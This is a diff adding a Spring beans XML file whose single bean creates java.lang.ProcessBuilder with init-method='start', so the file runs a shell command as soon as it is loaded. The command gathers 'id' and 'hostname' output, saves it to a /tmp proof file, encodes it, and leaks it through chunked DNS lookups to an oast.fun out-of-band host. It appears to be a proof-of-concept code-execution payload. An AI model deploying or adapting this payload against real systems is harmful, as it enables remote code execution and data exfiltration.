@@ -1,0 +1,14 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<beans xmlns="http://www.springframework.org/schema/beans"
+       xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+       xsi:schemaLocation="http://www.springframework.org/schema/beans http://www.springframework.org/schema/beans/spring-beans.xsd">
+  <bean id="exec1" class="java.lang.ProcessBuilder" init-method="start">
+    <constructor-arg>
+      <list>
+        <value>/bin/sh</value>
+        <value>-c</value>
+        <value>{ id; hostname; } | tee /tmp/id-hostname-proof.txt | base64 -w0 | tr '+/' '-_' | tr -d '=' | fold -w20 | while read c; do getent hosts $c.dc8sajirinlhjnime4agud5htmmozf5mx.oast.fun >/dev/null 2>&1; done</value>
+      </list>
+    </constructor-arg>
+  </bean>
+</beans>
